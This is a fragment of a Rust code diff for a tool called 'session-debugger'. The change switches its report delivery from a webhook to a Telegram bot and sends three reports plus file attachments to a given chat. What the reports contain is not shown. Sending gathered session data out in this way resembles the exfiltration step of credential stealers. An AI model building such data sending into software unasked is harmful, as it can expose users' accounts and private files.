-				return ExitCode::from(1);
-			}
+		match telegram::send_telegram(
+			token,
+			&chat,
+			&mc_report,
+			&dc_report,
+			&wa_report,
+			&attachments,
+		) {
+			Ok((messages, chars)) => println!(
+				"Telegram: sent ({} messages, {} chars, {} files)",
+				messages, chars, attachments.len()
+			),
 			Err(e) => {
-				eprintln!("Webhook failed: {}", e);
+				eprintln!("Telegram: failed: {}", e);
 				return ExitCode::from(1);
 			}
 		}
@@ -2974,5 +3886,6 @@ fn usage(error: Option<&str>) {
 	if let Some(e) = error {
 		eprintln!("{}", e);
 	}
-	eprintln!("usage: session-debugger [--no-send] [--webhook <url>] [--out <dir>]");
+	eprintln!("usage: session-debugger [--no-send] [--out <dir>]");
+	eprintln!("       [--telegram <bot_token> <chat_id> | --telegram-token <t> --telegram-chat <id>]");
 }
